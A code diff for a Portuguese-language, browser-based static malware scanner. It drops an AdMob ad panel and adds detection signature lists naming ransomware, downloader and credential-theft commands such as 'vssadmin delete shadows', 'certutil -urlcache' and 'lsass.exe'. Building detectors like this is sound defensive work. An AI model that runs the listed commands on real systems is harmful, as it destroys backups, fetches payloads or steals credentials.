@@ -4,7 +4,7 @@
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1.0">
 <meta name="theme-color" content="#06120c">
-<title>NeonAV Secure PRO ULTRA 2.0</title>
+<title>NeonAV Secure PRO ULTRA 2.0 • Detecção de Vírus & Malware</title>
 
 <style>
 :root{
@@ -35,7 +35,7 @@ body{
         var(--bg);
     color:var(--text);
     min-height:100vh;
-    padding-bottom:76px;
+    padding-bottom:20px;
 }
 
 button,input,select{ font:inherit; }
@@ -62,7 +62,7 @@ button{ cursor:pointer; }
     transition:opacity .4s ease-out, visibility .4s ease-out;
 }
 .cover.hidden{ opacity:0; visibility:hidden; pointer-events:none; }
-.cover-content{ text-align:center; padding:20px; max-width:880px; }
+.cover-content{ text-align:center; padding:20px; max-width:900px; }
 .cover-logo{
     font-size:110px;
     color:var(--green);
@@ -74,7 +74,7 @@ button{ cursor:pointer; }
     50%{ transform:scale(1.04); }
 }
 .cover-title{
-    font-size:44px;
+    font-size:42px;
     margin:12px 0 8px;
     color:var(--green);
     text-shadow:0 0 22px rgba(0,255,136,.45);
@@ -398,6 +398,18 @@ input:focus,select:focus{ border-color:var(--green); box-shadow:0 0 10px rgba(0,
     color:var(--green);
     vertical-align:middle;
 }
+.virus-family-tag{
+    display:inline-block;
+    font-size:10px;
+    padding:2px 8px;
+    border-radius:5px;
+    margin-left:6px;
+    background:#361019;
+    border:1px solid var(--red);
+    color:#ff9bb0;
+    font-weight:bold;
+    vertical-align:middle;
+}
 
 .score{ font-size:24px; font-weight:bold; }
 
@@ -465,104 +477,6 @@ input:focus,select:focus{ border-color:var(--green); box-shadow:0 0 10px rgba(0,
     font-size:13px;
 }
 .toggle input{ width:auto; accent-color:var(--green); }
-
-/* Monetização (Web + Ponte Android AdMob) */
-.monetization-panel{
-    border-color:rgba(67,181,255,.38);
-}
-.ad-slot-card{
-    background:#05110b;
-    border:1px dashed #195b3b;
-    border-radius:12px;
-    padding:12px;
-    margin-top:10px;
-}
-.ad-slot-head{
-    display:flex;
-    justify-content:space-between;
-    align-items:center;
-    gap:8px;
-    font-size:11px;
-    color:var(--muted);
-    margin-bottom:8px;
-}
-.ad-pill{
-    padding:2px 7px;
-    border-radius:5px;
-    font-size:10px;
-    font-weight:bold;
-    background:rgba(67,181,255,.16);
-    color:var(--blue);
-    border:1px solid rgba(67,181,255,.4);
-}
-.ad-pill.ready{
-    background:rgba(0,255,136,.16);
-    color:var(--green);
-    border-color:rgba(0,255,136,.45);
-}
-.ad-preview-box{
-    min-height:56px;
-    border-radius:9px;
-    background:linear-gradient(135deg,#071810,#0c2217);
-    border:1px solid #123b27;
-    padding:10px 12px;
-    display:flex;
-    align-items:center;
-    justify-content:space-between;
-    gap:10px;
-    font-size:12px;
-}
-.ad-grid-2{
-    display:grid;
-    grid-template-columns:1fr 1fr;
-    gap:8px;
-    margin-top:10px;
-}
-.ad-input-group{
-    margin-top:10px;
-}
-.ad-input-group label{
-    display:block;
-    font-size:11px;
-    color:var(--muted);
-    margin-bottom:4px;
-}
-.ad-status-bar{
-    margin-top:10px;
-    padding:8px 10px;
-    border-radius:8px;
-    font-size:11px;
-    background:#04100a;
-    border:1px solid var(--border);
-    color:var(--muted);
-}
-
-/* Banner Rodapé Fixo Não Intrusivo */
-.sticky-banner-bar{
-    position:fixed;
-    left:0;
-    right:0;
-    bottom:0;
-    z-index:40;
-    background:rgba(4,13,9,.96);
-    border-top:1px solid var(--border);
-    padding:8px 16px;
-    display:flex;
-    align-items:center;
-    justify-content:center;
-    gap:14px;
-    backdrop-filter:blur(6px);
-}
-.sticky-banner-bar.hidden{ display:none; }
-.sticky-ad-badge{
-    font-size:10px;
-    font-weight:bold;
-    padding:2px 6px;
-    border-radius:4px;
-    background:rgba(255,230,109,.15);
-    color:var(--yellow);
-    border:1px solid rgba(255,230,109,.4);
-}
 
 /* Firewall / IPS Simulado */
 .firewall-grid{
@@ -720,7 +634,7 @@ input:focus,select:focus{ border-color:var(--green); box-shadow:0 0 10px rgba(0,
 @media(max-width:700px){
     .app{ padding:10px; }
     header{ flex-direction:column; align-items:flex-start; }
-    .dashboard,.firewall-grid,.test-summary,.ad-grid-2{ grid-template-columns:1fr; }
+    .dashboard,.firewall-grid,.test-summary{ grid-template-columns:1fr; }
     .filters{ grid-template-columns:1fr; }
     .result-grid{ grid-template-columns:repeat(2,1fr); }
     .result-head{ flex-direction:column; }
@@ -736,21 +650,20 @@ input:focus,select:focus{ border-color:var(--green); box-shadow:0 0 10px rgba(0,
     <div class="cover-content">
         <div class="cover-logo">🛡️</div>
         <h2 class="cover-title">NeonAV Secure PRO ULTRA 2.0</h2>
-        <div class="cover-subtitle">Análise Estática Local Real • Simulador IPS Educativo • 12 Testes Automatizados</div>
+        <div class="cover-subtitle">Detecção Heurística de Vírus & Malware • Análise Estática Real • 14 Testes QA</div>
         
         <div class="cover-features">
-            <span class="cover-feature">SHA-512 WebCrypto</span>
-            <span class="cover-feature">Entropia de Shannon</span>
-            <span class="cover-feature">Validação Estrita de Entradas</span>
+            <span class="cover-feature">Motor Anti-Ransomware & Trojan</span>
+            <span class="cover-feature">Inspeção de APIs PE & APK</span>
+            <span class="cover-feature">SHA-512 + Entropia Shannon</span>
             <span class="cover-feature">Separação Real vs. Simulação</span>
-            <span class="cover-feature">Suíte QA (12 Testes)</span>
-            <span class="cover-feature">AdMob Ready + WebView Bridge</span>
+            <span class="cover-feature">Suíte QA (14 Testes)</span>
         </div>
 
         <div class="cover-actions">
-            <button class="cover-btn primary" id="coverStartBtn">🚀 Acessar Painel 2.0</button>
-            <button class="cover-btn secondary" id="coverTestBtn">🧪 Abrir Amostras Sintéticas</button>
-            <button class="cover-btn secondary" id="coverQaBtn">⚙️ Executar 12 Testes Automatizados</button>
+            <button class="cover-btn primary" id="coverStartBtn">🚀 Acessar Painel Anti-Malware</button>
+            <button class="cover-btn secondary" id="coverTestBtn">🦠 Abrir Amostras de Vírus Sintéticos</button>
+            <button class="cover-btn secondary" id="coverQaBtn">⚙️ Executar 14 Testes Automatizados</button>
         </div>
     </div>
 </div>
@@ -761,31 +674,31 @@ input:focus,select:focus{ border-color:var(--green); box-shadow:0 0 10px rgba(0,
     <div class="brand">
         <div class="logo">🛡️</div>
         <div>
-            <h1>NeonAV Secure PRO ULTRA <span class="version-tag">v2.0</span></h1>
-            <div class="subtitle">Inspeção Estática Local • Validação Heurística de URL • Laboratório IPS</div>
+            <h1>NeonAV Secure PRO ULTRA <span class="version-tag">v2.0 ANTI-MALWARE</span></h1>
+            <div class="subtitle">Detecção Estática de Vírus, Ransomware, Trojans, Macros & URLs Maliciosas</div>
         </div>
     </div>
-    <div class="status" id="status">● SISTEMA PRONTO</div>
+    <div class="status" id="status">● MOTOR ANTI-MALWARE ATIVO</div>
 </header>
 
 <!-- Navegação -->
 <nav class="nav-tabs" aria-label="Módulos do Sistema">
     <button class="tab-btn active" data-tab="scannerTab">
-        🔍 Scanner Estático <span class="mode-pill mode-real">Análise Real</span>
+        🦠 Detector de Vírus & Malware <span class="mode-pill mode-real">Análise Real</span>
     </button>
     <button class="tab-btn" data-tab="firewallTab">
         🛡️ Firewall / IPS <span class="mode-pill mode-sim">Simulação</span>
     </button>
     <button class="tab-btn" data-tab="qaTab">
-        🧪 Testes Automatizados <span class="mode-pill mode-qa">12 Testes</span>
+        🧪 Testes Automatizados <span class="mode-pill mode-qa">14 Testes</span>
     </button>
 </nav>
 
-<!-- ================= ABA 1: SCANNER REAL ================= -->
+<!-- ================= ABA 1: SCANNER REAL ANTI-VÍRUS ================= -->
 <div id="scannerTab" class="tab-content active">
 
     <div class="context-banner real">
-        <span><strong>Modo de Inspeção Local Real:</strong> Os arquivos são processados 100% no navegador (SHA-512 real, entropia de Shannon e leitura de assinatura/texto). URLs passam por análise estrutural estática sem tráfego externo.</span>
+        <span><strong>Motor de Detecção Estática Local:</strong> Varre arquivos reais 100% offline buscando assinaturas de Ransomware, Trojans/RATs, Macros maliciosas, APIs de injeção em executáveis Windows (MZ/PE), permissões abusivas em APKs, entropia de empacotadores (UPX) e SHA-512.</span>
     </div>
 
     <section class="dashboard">
@@ -794,19 +707,19 @@ input:focus,select:focus{ border-color:var(--green); box-shadow:0 0 10px rgba(0,
             <div class="metric-value green" id="totalFiles">0</div>
         </div>
         <div class="card">
-            <div class="metric-title">Risco Baixo</div>
+            <div class="metric-title">Limpos (Baixo)</div>
             <div class="metric-value green" id="lowCount">0</div>
         </div>
         <div class="card">
-            <div class="metric-title">Risco Médio</div>
+            <div class="metric-title">Suspeitos (Médio)</div>
             <div class="metric-value yellow" id="mediumCount">0</div>
         </div>
         <div class="card">
-            <div class="metric-title">Risco Alto</div>
+            <div class="metric-title">Ameaças (Alto)</div>
             <div class="metric-value orange" id="highCount">0</div>
         </div>
         <div class="card">
-            <div class="metric-title">Risco Crítico</div>
+            <div class="metric-title">Vírus / Crítico</div>
             <div class="metric-value red" id="criticalCount">0</div>
         </div>
     </section>
@@ -814,13 +727,13 @@ input:focus,select:focus{ border-color:var(--green); box-shadow:0 0 10px rgba(0,
     <div class="main">
         <main>
             <section class="panel">
-                <h2>🔍 Área de Inspeção de Arquivos</h2>
+                <h2>🦠 Área de Quarentena & Varredura de Vírus</h2>
 
                 <div class="dropzone" id="dropzone">
                     <div>
-                        <div class="drop-icon">📁</div>
-                        <strong>Arraste arquivos reais aqui</strong>
-                        <div style="margin:8px;color:var(--muted)">ou selecione do dispositivo para análise offline</div>
+                        <div class="drop-icon">🧬</div>
+                        <strong>Arraste arquivos suspeitos, scripts, documentos ou APKs aqui</strong>
+                        <div style="margin:8px;color:var(--muted)">Varredura estática local sem execução do arquivo</div>
                         <input type="file" id="fileInput" multiple style="display:none">
                         <button class="btn primary" id="selectBtn">Selecionar arquivos</button>
                     </div>
@@ -829,18 +742,18 @@ input:focus,select:focus{ border-color:var(--green); box-shadow:0 0 10px rgba(0,
                 <!-- Análise Estrutural de URL -->
                 <div style="margin-top:16px; border-top:1px solid var(--border); padding-top:16px;">
                     <label class="metric-title" for="urlInput" style="display:block; margin-bottom:8px;">
-                        🌐 Validação Estrutural de URL (Lexical & Phishing Heuristics)
+                        🌐 Verificador de Links Maliciosos, Phishing & Dropper URLs
                     </label>
                     <div style="display:flex; gap:10px;">
-                        <input type="text" id="urlInput" placeholder="https://exemplo.com/login" maxlength="2048" autocomplete="off">
+                        <input type="text" id="urlInput" placeholder="https://exemplo.com/update.exe" maxlength="2048" autocomplete="off">
                         <button class="btn primary" id="scanUrlBtn" style="white-space:nowrap;">Analisar URL</button>
                     </div>
                     <div class="validation-msg" id="urlValidationMsg" role="alert"></div>
                 </div>
 
                 <div class="actions">
-                    <button class="btn primary" id="scanBtn">🛡️ Processar Fila (<span id="queueCount">0</span>)</button>
-                    <button class="btn blue" id="testBtn">🧪 Gerar Amostra Sintética</button>
+                    <button class="btn primary" id="scanBtn">🛡️ Iniciar Varredura (<span id="queueCount">0</span>)</button>
+                    <button class="btn blue" id="testBtn">🦠 Amostras Sintéticas de Vírus</button>
                     <button class="btn" id="jsonBtn">Exportar JSON</button>
                     <button class="btn" id="csvBtn">Exportar CSV</button>
                     <button class="btn" id="htmlBtn">Relatório HTML</button>
@@ -850,24 +763,24 @@ input:focus,select:focus{ border-color:var(--green); box-shadow:0 0 10px rgba(0,
                 <div class="progress">
                     <div class="progress-bar" id="progressBar"></div>
                 </div>
-                <div class="progress-text" id="progressText">Aguardando arquivos reais ou URLs validadas...</div>
+                <div class="progress-text" id="progressText">Aguardando arquivos ou URLs para inspeção heurística...</div>
             </section>
 
             <section class="panel">
-                <h2>📋 Laudos Técnicos</h2>
+                <h2>📋 Laudos Forenses & Classificação de Ameaças</h2>
 
                 <div class="filters">
-                    <input id="searchInput" placeholder="🔎 Filtrar por nome, SHA-512, URL ou IOC...">
+                    <input id="searchInput" placeholder="🔎 Filtrar por nome, família de vírus, SHA-512 ou IOC...">
                     <select id="riskFilter">
                         <option value="all">Todos os níveis</option>
-                        <option value="low">Baixo (0–24)</option>
-                        <option value="medium">Médio (25–49)</option>
-                        <option value="high">Alto (50–74)</option>
-                        <option value="critical">Crítico (75–100)</option>
+                        <option value="low">Limpo / Baixo (0–24)</option>
+                        <option value="medium">Suspeito / Médio (25–49)</option>
+                        <option value="high">Ameaça / Alto (50–74)</option>
+                        <option value="critical">Vírus / Crítico (75–100)</option>
                     </select>
                     <select id="sortSelect">
                         <option value="new">Mais recentes</option>
-                        <option value="score">Maior pontuação</option>
+                        <option value="score">Maior nível de infecção</option>
                         <option value="name">Nome (A–Z)</option>
                         <option value="size">Tamanho</option>
                     </select>
@@ -881,45 +794,49 @@ input:focus,select:focus{ border-color:var(--green); box-shadow:0 0 10px rgba(0,
 
         <aside>
             <section class="panel">
-                <h2>📊 Distribuição de Risco</h2>
-                <div class="metric-title">Score Médio</div>
+                <h2>📊 Índice de Ameaças</h2>
+                <div class="metric-title">Score Médio de Risco</div>
                 <div class="metric-value green" id="averageScore">0</div>
 
                 <div class="stats-bar">
-                    <div class="stats-label"><span>Baixo</span><span id="lowPercent">0%</span></div>
+                    <div class="stats-label"><span>Limpo (Baixo)</span><span id="lowPercent">0%</span></div>
                     <div class="stats-track"><div class="stats-fill" id="lowFill" style="width:0%"></div></div>
                 </div>
                 <div class="stats-bar">
-                    <div class="stats-label"><span>Médio</span><span id="mediumPercent">0%</span></div>
+                    <div class="stats-label"><span>Suspeito (Médio)</span><span id="mediumPercent">0%</span></div>
                     <div class="stats-track"><div class="stats-fill" id="mediumFill" style="width:0%;background:var(--yellow)"></div></div>
                 </div>
                 <div class="stats-bar">
-                    <div class="stats-label"><span>Alto</span><span id="highPercent">0%</span></div>
+                    <div class="stats-label"><span>Ameaça (Alto)</span><span id="highPercent">0%</span></div>
                     <div class="stats-track"><div class="stats-fill" id="highFill" style="width:0%;background:var(--orange)"></div></div>
                 </div>
                 <div class="stats-bar">
-                    <div class="stats-label"><span>Crítico</span><span id="criticalPercent">0%</span></div>
+                    <div class="stats-label"><span>Vírus (Crítico)</span><span id="criticalPercent">0%</span></div>
                     <div class="stats-track"><div class="stats-fill" id="criticalFill" style="width:0%;background:var(--red)"></div></div>
                 </div>
             </section>
 
             <section class="panel">
-                <h2>⚙️ Parâmetros do Motor</h2>
+                <h2>⚙️ Camadas do Motor Anti-Vírus</h2>
                 <div class="toggle">
-                    <span>Extrair URLs e IPs (IOCs)</span>
-                    <input type="checkbox" id="cfgUrls" checked>
+                    <span>Assinaturas de Vírus & Ransomware</span>
+                    <input type="checkbox" id="cfgIoc" checked>
                 </div>
                 <div class="toggle">
-                    <span>Cálculo de Entropia Shannon</span>
+                    <span>Inspeção Binária (APIs PE & APK)</span>
+                    <input type="checkbox" id="cfgBinary" checked>
+                </div>
+                <div class="toggle">
+                    <span>Detecção de Ofuscação & Entropia</span>
                     <input type="checkbox" id="cfgEntropy" checked>
                 </div>
                 <div class="toggle">
-                    <span>Verificar Extensão & Magic Bytes</span>
+                    <span>Magic Bytes & Dupla Extensão</span>
                     <input type="checkbox" id="cfgExtension" checked>
                 </div>
                 <div class="toggle">
-                    <span>Assinaturas Heurísticas & Phishing</span>
-                    <input type="checkbox" id="cfgIoc" checked>
+                    <span>Extração de C2 / URLs e IPs</span>
+                    <input type="checkbox" id="cfgUrls" checked>
                 </div>
 
                 <div style="margin-top:15px">
@@ -930,73 +847,6 @@ input:focus,select:focus{ border-color:var(--green); box-shadow:0 0 10px rgba(0,
                         <option value="25">25 MB</option>
                         <option value="50">50 MB</option>
                     </select>
-                </div>
-            </section>
-
-            <section class="panel monetization-panel" id="monetizationPanel">
-                <h2>💰 Monetização & AdMob Ready</h2>
-                <div class="meta" id="monetizationModeLabel">
-                    Ambiente: Navegador Web (Simulação Segura de Slots)
-                </div>
-
-                <!-- Slot Native Advanced / Patrocínio -->
-                <div class="ad-slot-card">
-                    <div class="ad-slot-head">
-                        <span>NATIVE / BANNER SLOT • PUBLICIDADE</span>
-                        <span class="ad-pill" id="adRuntimeBadge">WEB FALLBACK</span>
-                    </div>
-                    <div class="ad-preview-box" id="bannerAdSlot">
-                        <div>
-                            <strong style="color:var(--green);">NeonAV Pro • Espaço Patrocinado</strong>
-                            <div class="meta" style="margin-top:2px;" id="bannerAdUnitText">Configure seus IDs AdMob abaixo</div>
-                        </div>
-                        <button class="btn" id="refreshBannerBtn" style="padding:6px 10px;font-size:11px;">Atualizar</button>
-                    </div>
-                </div>
-
-                <div class="ad-grid-2">
-                    <button class="btn blue" id="triggerInterstitialBtn">📺 Testar Interstitial</button>
-                    <button class="btn primary" id="triggerRewardedBtn">🎁 Testar Rewarded</button>
-                </div>
-
-                <div class="toggle" style="margin-top:10px;">
-                    <span>Banner Rodapé Fixo</span>
-                    <input type="checkbox" id="cfgStickyBanner" checked>
-                </div>
-
-                <div class="toggle">
-                    <span>Interstitial após Fila (Cooldown 90s)</span>
-                    <input type="checkbox" id="cfgPostScanAd">
-                </div>
-
-                <div class="ad-input-group">
-                    <label for="admobAppIdInput">AdMob App ID (ca-app-pub-XXXX~YYYY)</label>
-                    <input type="text" id="admobAppIdInput" placeholder="ca-app-pub-XXXXXXXXXXXXXXXX~YYYYYYYYYY" autocomplete="off">
-                </div>
-                <div class="ad-input-group">
-                    <label for="admobBannerIdInput">AdMob Banner Unit ID (ca-app-pub-XXXX/ZZZZ)</label>
-                    <input type="text" id="admobBannerIdInput" placeholder="ca-app-pub-XXXXXXXXXXXXXXXX/ZZZZZZZZZZ" autocomplete="off">
-                </div>
-                <div class="ad-input-group">
-                    <label for="admobInterstitialIdInput">AdMob Interstitial Unit ID</label>
-                    <input type="text" id="admobInterstitialIdInput" placeholder="ca-app-pub-XXXXXXXXXXXXXXXX/ZZZZZZZZZZ" autocomplete="off">
-                </div>
-                <div class="ad-input-group">
-                    <label for="admobRewardedIdInput">AdMob Rewarded Unit ID</label>
-                    <input type="text" id="admobRewardedIdInput" placeholder="ca-app-pub-XXXXXXXXXXXXXXXX/ZZZZZZZZZZ" autocomplete="off">
-                </div>
-                <div class="ad-input-group">
-                    <label for="admobNativeIdInput">AdMob Native Advanced Unit ID</label>
-                    <input type="text" id="admobNativeIdInput" placeholder="ca-app-pub-XXXXXXXXXXXXXXXX/ZZZZZZZZZZ" autocomplete="off">
-                </div>
-
-                <div class="ad-status-bar" id="adValidationStatus">
-                    Status de Prontidão: Aguardando validação de IDs.
-                </div>
-
-                <div class="actions" style="margin-top:10px;">
-                    <button class="btn primary" id="saveMonetizationBtn">Validar & Salvar IDs</button>
-                    <button class="btn danger" id="resetMonetizationBtn" style="padding:8px 12px;">Limpar</button>
                 </div>
             </section>
 
@@ -1065,15 +915,15 @@ input:focus,select:focus{ border-color:var(--green); box-shadow:0 0 10px rgba(0,
 <div id="qaTab" class="tab-content">
 
     <div class="context-banner qa">
-        <span><strong>Suíte de Verificação Automatizada (12 Testes):</strong> Valida sanitização XSS, validação de URL/arquivo, entropia de Shannon, SHA-512, heurística, classificação de risco, ordenação, filtros, exportação JSON/CSV e regras de monetização AdMob/Cooldown.</span>
+        <span><strong>Suíte de Verificação Automatizada (14 Testes):</strong> Valida sanitização XSS, validação de URL/arquivo, entropia de Shannon, SHA-512, detecção de vírus (Ransomware, Trojan, APIs PE/APK, Macros, URLs C2), classificação de risco, ordenação, filtros e exportação JSON/CSV.</span>
     </div>
 
     <section class="panel" style="display:flex; justify-content:space-between; align-items:center; flex-wrap:wrap; gap:15px;">
         <div>
-            <h2 style="margin-bottom:5px;">🧪 Diagnóstico & Testes Unitários (12 Asserções)</h2>
-            <div style="color:var(--muted); font-size:13px;">Executa asserções reais contra as funções internas do NeonAV 2.0.</div>
+            <h2 style="margin-bottom:5px;">🧪 Diagnóstico & Testes Unitários (14 Asserções)</h2>
+            <div style="color:var(--muted); font-size:13px;">Executa asserções reais contra o motor anti-vírus e funções internas do NeonAV 2.0.</div>
         </div>
-        <button class="btn purple" id="runTestsBtn">▶ Executar 12 Testes</button>
+        <button class="btn purple" id="runTestsBtn">▶ Executar 14 Testes</button>
     </section>
 
     <div class="test-summary">
@@ -1098,54 +948,49 @@ input:focus,select:focus{ border-color:var(--green); box-shadow:0 0 10px rgba(0,
     <section class="panel">
         <h2>📋 Resultados das Asserções</h2>
         <div id="qaResults">
-            <div class="empty">Clique em "Executar 12 Testes" para iniciar a validação.</div>
+            <div class="empty">Clique em "Executar 14 Testes" para iniciar a validação.</div>
         </div>
     </section>
 </div>
 
 <div class="footer">
-    NeonAV Secure PRO ULTRA 2.0 • Análise Estática Local & Laboratório Educativo • Uso Defensivo
+    NeonAV Secure PRO ULTRA 2.0 • Detector Estático de Vírus & Malware • Uso Defensivo
 </div>
 
 </div>
 
-<!-- Banner Rodapé Fixo (Não intrusivo) -->
-<aside class="sticky-banner-bar" id="stickyBannerBar" aria-label="Espaço Publicitário">
-    <span class="sticky-ad-badge">ANÚNCIO</span>
-    <span style="font-size:12px;color:var(--text);" id="stickyBannerText">
-        NeonAV Secure PRO ULTRA 2.0 • Slot Banner Pronto (320x50 / Adaptativo)
-    </span>
-    <button class="btn" id="closeStickyBannerBtn" style="padding:4px 9px;font-size:11px;" aria-label="Ocultar Banner">Ocultar</button>
-</aside>
-
-<!-- Modal de Amostras Sintéticas -->
+<!-- Modal de Amostras Sintéticas de Vírus -->
 <div class="modal" id="testModal" role="dialog" aria-modal="true" aria-labelledby="modalTitle">
     <div class="modal-box">
         <button class="close" id="closeModal" aria-label="Fechar">×</button>
-        <h2 id="modalTitle">🧪 Gerador de Amostras Sintéticas (Inofensivas)</h2>
+        <h2 id="modalTitle">🦠 Gerador de Amostras Sintéticas de Vírus (Inofensivas)</h2>
         <p style="color:var(--muted); font-size:13px;">
-            Gera arquivos em memória marcados como <strong>[AMOSTRA SINTÉTICA]</strong> para validar o comportamento do motor heurístico sem riscos.
+            Gera arquivos de teste em memória marcados como <strong>[AMOSTRA SINTÉTICA]</strong> contendo assinaturas textuais/estruturais de ameaças reais para validar o detector sem riscos.
         </p>
 
         <div class="test-file">
-            <div><strong>Documento Limpo (.txt)</strong><div class="meta">Texto comum sem padrões suspeitos</div></div>
+            <div><strong>Documento Limpo (.txt)</strong><div class="meta">Texto comum sem padrões maliciosos</div></div>
             <button class="btn primary" data-test="clean">Adicionar à Fila</button>
         </div>
         <div class="test-file">
-            <div><strong>Script Ofuscado (.js)</strong><div class="meta">Simula eval(), atob() e captura de teclado</div></div>
-            <button class="btn warning" data-test="js">Adicionar à Fila</button>
+            <div><strong>Ransomware Locker (.bat)</strong><div class="meta">Simula exclusão de Shadow Copies (vssadmin) e nota de resgate</div></div>
+            <button class="btn danger" data-test="ransomware">Adicionar à Fila</button>
         </div>
         <div class="test-file">
-            <div><strong>Coletor de Sessão (.js)</strong><div class="meta">Simula leitura de cookie/localStorage + sendBeacon</div></div>
-            <button class="btn warning" data-test="stealer">Adicionar à Fila</button>
+            <div><strong>Trojan Injetor PE (.exe simulado)</strong><div class="meta">Cabeçalho MZ + APIs VirtualAllocEx / WriteProcessMemory / CreateRemoteThread</div></div>
+            <button class="btn danger" data-test="trojan_pe">Adicionar à Fila</button>
         </div>
         <div class="test-file">
-            <div><strong>Dropper PowerShell (.ps1)</strong><div class="meta">Simula -EncodedCommand e Invoke-Expression</div></div>
-            <button class="btn danger" data-test="powershell">Adicionar à Fila</button>
+            <div><strong>Trojan Bancário Android (.apk simulado)</strong><div class="meta">Cabeçalho ZIP/APK + permissões BIND_ACCESSIBILITY_SERVICE e READ_SMS</div></div>
+            <button class="btn danger" data-test="trojan_apk">Adicionar à Fila</button>
         </div>
         <div class="test-file">
-            <div><strong>Página de Phishing (.html)</strong><div class="meta">Formulário de senha apontando para destino externo</div></div>
-            <button class="btn danger" data-test="phishing">Adicionar à Fila</button>
+            <div><strong>Dropper PowerShell (.ps1)</strong><div class="meta">Simula -EncodedCommand, Invoke-Expression e download C2</div></div>
+            <button class="btn warning" data-test="powershell">Adicionar à Fila</button>
+        </div>
+        <div class="test-file">
+            <div><strong>Macro Vírus Office (.docm)</strong><div class="meta">Simula AutoOpen + WScript.Shell + execução oculta</div></div>
+            <button class="btn warning" data-test="macro">Adicionar à Fila</button>
         </div>
     </div>
 </div>
@@ -1243,7 +1088,7 @@ function validateFileInput(file, maxMB) {
 }
 
 /* =========================================================
-   2. MOTOR CRIPTOGRÁFICO, HEURÍSTICO, FILTROS & EXPORTAÇÃO
+   2. MOTOR CRIPTOGRÁFICO, DETECTOR DE VÍRUS & HEURÍSTICAS
 ========================================================= */
 async function computeSHA512(buffer) {
     if (window.crypto && window.crypto.subtle) {
@@ -1276,24 +1121,87 @@ function detectMagicSignature(bytes) {
     const hex = Array.from(bytes.slice(0, 4)).map(b => b.toString(16).padStart(2, "0").toUpperCase()).join(" ");
     if (bytes[0] === 0x4D && bytes[1] === 0x5A) return "Executável Windows (MZ/PE)";
     if (bytes[0] === 0x7F && bytes[1] === 0x45 && bytes[2] === 0x4C && bytes[3] === 0x46) return "Executável Linux (ELF)";
-    if (bytes[0] === 0x50 && bytes[1] === 0x4B && bytes[2] === 0x03 && bytes[3] === 0x04) return "Arquivo Compactado / APK / JAR (ZIP)";
+    if (bytes[0] === 0x50 && bytes[1] === 0x4B && bytes[2] === 0x03 && bytes[3] === 0x04) return "Arquivo Compactado / APK / Office XML (ZIP)";
     if (bytes[0] === 0x25 && bytes[1] === 0x50 && bytes[2] === 0x44 && bytes[3] === 0x46) return "Documento PDF";
+    if (bytes[0] === 0xD0 && bytes[1] === 0xCF && bytes[2] === 0x11 && bytes[3] === 0xE0) return "Documento Legacy OLE2 (DOC/XLS/PPT)";
     return `Binário/Texto (${hex})`;
 }
 
-const HEURISTIC_RULES = [
-    { name: "Captura de Senha em Formulário", score: 15, patterns: ['type="password"', "type='password'", 'name="senha"', 'name="passwd"'] },
-    { name: "Envio Externo de Formulário", score: 18, patterns: ['action="http://', "action='http://", 'action="//'] },
-    { name: "Interceptação de Teclado (Keylogger)", score: 20, patterns: ["keydown", "keypress", "document.onkeydown", "keyboardevent"] },
-    { name: "Exfiltração / Coleta de Sessão (Stealer)", score: 22, patterns: ["document.cookie", "navigator.sendbeacon", "localstorage.getitem"] },
-    { name: "Ofuscação Dinâmica de Código", score: 16, patterns: ["eval(", "atob(", "function(", "fromcharcode", "unescape("] },
-    { name: "Execução PowerShell Suspeita", score: 25, patterns: ["powershell", "-encodedcommand", "invoke-expression", "iex ", "set-executionpolicy"] },
-    { name: "Chamada de Shell / Processo", score: 18, patterns: ["/bin/sh", "/bin/bash", "cmd.exe", "child_process", "shell_execute"] },
-    { name: "Persistência no Sistema", score: 20, patterns: ["currentversion\\run", "schtasks", "crontab", "autorun.inf"] }
+const VIRUS_SIGNATURES = [
+    {
+        family: "Ransomware.Locker",
+        name: "Sabotagem de Backup & Sombra (Ransomware)",
+        score: 40,
+        patterns: ["vssadmin delete shadows", "wbadmin delete catalog", "recoveryenabled no", "your files are encrypted", "all your files have been encrypted", "decrypt_instructions"]
+    },
+    {
+        family: "Trojan.Downloader",
+        name: "Dropper / Download Remoto de Payload",
+        score: 26,
+        patterns: ["urldownloadtofile", "invoke-webrequest", "downloadstring(", "certutil -urlcache", "bitsadmin /transfer", "curl -fs", "wget -q"]
+    },
+    {
+        family: "Trojan.Agent",
+        name: "Execução PowerShell Ofuscada / Oculta",
+        score: 28,
+        patterns: ["powershell", "-encodedcommand", "invoke-expression", "iex ", "set-executionpolicy bypass", "-windowstyle hidden", "-w hidden"]
+    },
+    {
+        family: "Macro.Malware",
+        name: "Macro Automática Maliciosa (Office/VBS)",
+        score: 28,
+        patterns: ["autoopen", "document_open", "workbook_open", "wscript.shell", "createobject(\"shell", "createobject('shell"]
+    },
+    {
+        family: "Miner.Cryptojacker",
+        name: "Mineração Oculta de Criptomoedas",
+        score: 30,
+        patterns: ["stratum+tcp://", "stratum+ssl://", "xmrig", "coinhive", "cryptonight", "minergate"]
+    },
+    {
+        family: "Spyware.Stealer",
+        name: "Coleta de Credenciais / Sessão / Keylogger",
+        score: 24,
+        patterns: ["document.cookie", "navigator.sendbeacon", "localstorage.getitem", "document.onkeydown", "getasynckeystate", "lsass.exe"]
+    },
+    {
+        family: "Phishing.Credential",
+        name: "Formulário de Captura de Senha Externo",
+        score: 20,
+        patterns: ['type="password"', "type='password'", 'action="http://', "action='http://"]
+    },
+    {
+        family: "Obfuscator.Script",
+        name: "Ofuscação Dinâmica de Código",
+        score: 18,
+        patterns: ["eval(atob(", "fromcharcode", "unescape(", "eval(function(p,a,c,k,e"]
+    },
+    {
+        family: "Persistence.Worm",
+        name: "Persistência em Registro / Inicialização",
+        score: 22,
+        patterns: ["currentversion\\run", "schtasks /create", "crontab -e", "autorun.inf", "reg add hkcu\\software\\microsoft\\windows\\currentversion\\run"]
+    }
+];
+
+const PE_SUSPICIOUS_APIS = [
+    "virtualallocex", "writeprocessmemory", "createremotethread",
+    "ntunmapviewofsection", "setwindowshookex", "openprocess",
+    "loadlibrarya", "getprocaddress", "shellexecutea", "winexec"
+];
+
+const APK_DANGEROUS_PERMISSIONS = [
+    "android.permission.bind_accessibility_service",
+    "android.permission.send_sms",
+    "android.permission.read_sms",
+    "android.permission.receive_sms",
+    "android.permission.request_install_packages",
+    "android.permission.system_alert_window",
+    "dalvik.system.dexclassloader"
 ];
 
 const SUSPICIOUS_EXTENSIONS = [
-    ".exe", ".scr", ".bat", ".cmd", ".ps1", ".vbs", ".vbe", ".js", ".jse", ".hta", ".msi", ".dll", ".jar", ".apk", ".com", ".pif", ".reg"
